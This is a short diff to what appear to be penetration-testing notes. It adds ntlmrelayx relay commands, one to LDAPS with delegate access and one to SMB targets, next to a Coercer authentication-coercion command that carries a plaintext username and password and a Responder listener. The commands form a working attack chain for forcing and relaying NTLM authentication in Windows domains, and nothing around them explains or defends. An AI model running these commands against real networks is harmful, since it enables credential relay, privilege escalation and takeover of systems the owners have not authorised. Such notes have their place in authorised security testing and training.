@@ -452,6 +452,10 @@ HTTP
 Coercer 1.6
 python3 Coercer.py -t 172.16.117.60 -u 'plaintext$' -p 'o6@ekK5#rlw2rAe' -wh SUPPORTPC2( WebDAV host | Responder's Machine Name) -wp 80 -v
 sudo python3 Responder.py -I ens192 -v
+
+Listener alternatives:
+or sudo python3 ntlmrelayx.py -t ldaps://dc_ip --delegate-access -smb2support(ldap)
+or sudo python3 ntlmrelayx.py -tf relay_targets.txt -smb2support(smb)
 ```
 
 ### Persistence
